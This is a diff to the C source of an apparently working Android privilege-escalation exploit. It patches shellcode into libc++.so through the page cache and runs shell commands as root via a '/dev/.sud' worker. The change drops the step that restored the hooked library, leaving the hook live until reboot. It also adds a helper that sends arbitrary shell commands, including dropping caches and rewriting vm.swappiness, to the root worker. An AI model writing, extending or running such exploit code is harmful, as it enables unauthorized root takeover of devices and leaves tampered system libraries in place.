@@ -16,6 +16,7 @@
 #include <sys/stat.h>
 #include <time.h>
 #include <sys/utsname.h>
+#include <sys/system_properties.h>
 #include <netinet/in.h>
 #include <arpa/inet.h>
 #include <jni.h>
@@ -577,15 +578,6 @@ static int patch_hook(const char *lib, const char *sym,
     return ret;
 }
 
-static void restore_hook(struct PatchRestore *r, struct Reporter *reporter) {
-    if (!r->valid) return;
-    REPORTLN("* restore trampoline in %s", r->lib);
-    patch_file_cbc(r->lib, (char *)r->tramp_orig, 16, (size_t)r->tramp_aligned, 0, reporter);
-    if (r->shell_orig) {
-        REPORTLN("* restore shellcode in %s", r->lib);
-        patch_file_cbc(r->lib, r->shell_orig, r->shell_padded, (size_t)r->shell_off, 0, reporter);
-    }
-}
 
 static void fadvise_drop(const char *path, struct Reporter *reporter) {
     int fd = open(path, O_RDONLY);
@@ -621,6 +613,45 @@ static int sud_connect(void) {
         return -1;
     }
     return fd;
+}
+
+/* Run a shell command via /dev/.sud, retrying briefly while the worker binds. */
+static int sud_command(const char *cmd) {
+    size_t len = strlen(cmd);
+    if (len == 0 || len > 256) return -1;
+    int fd = -1;
+    for (int i = 0; i < 20; i++) {
+        fd = sud_connect();
+        if (fd >= 0) break;
+        usleep(100000);
+    }
+    if (fd < 0) return -1;
+    ssize_t n = write(fd, cmd, len);
+    close(fd);
+    return n == (ssize_t)len ? 0 : -1;
+}
+
+/* Evict clean page cache (splice strays) and restore vm.swappiness.
+ * zram0/writeback_limit=0 remains intact to block backing-device writes. */
+static void flush_strays(struct Reporter *reporter) {
+    if (!has_marker("/dev/dfm0")) {
+        REPORTLN("! no root worker: cannot flush strays / restore swappiness");
+        return;
+    }
+    char prop[PROP_VALUE_MAX] = {0};
+    int sw = 130;
+    if (__system_property_get("sys.sysctl.swappiness", prop) > 0) {
+        int v = atoi(prop);
+        if (v >= 1 && v <= 200) sw = v;
+    }
+    char cmd[128];
+    snprintf(cmd, sizeof(cmd),
+             "sync; echo 1 > /proc/sys/vm/drop_caches; echo %d > /proc/sys/vm/swappiness\n",
+             sw);
+    if (sud_command(cmd) == 0)
+        REPORTLN("* stray page-cache flushed + vm.swappiness restored to %d", sw);
+    else
+        REPORTLN("! flush/swappiness restore failed: worker connect/write error");
 }
 
 static int is_fresh(const char *p, time_t t0) {
@@ -751,6 +782,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                 rc = 0;
                 REPORTLN("***SUCCESS*** (daemon + ko confirmed, wb-closed: %s)",
                          saw_dfwb ? "YES" : "NO");
+                flush_strays(reporter);
                 if (!g_fast_mode) {
                     int sec;
                     for (sec = 0; sec < 300 && !g_window_close; sec++) {
@@ -775,7 +807,10 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
 done:
     if (rc == 3) REPORTLN("***FAILED***: failed to patch files");
     REPORTLN("=== cleanup ===");
-    restore_hook(&libcxx_r, reporter);
+    /* Leave the page-cache hook intact until reboot instead of re-splicing
+     * live libc++.so text; on-disk bytes are untouched. */
+    REPORTLN("* libc++ hook left in page cache (cleared by next reboot)");
+    flush_strays(reporter);
     fadvise_drop(kCrashDump, reporter);
     free(libcxx_r.shell_orig);
     return rc;
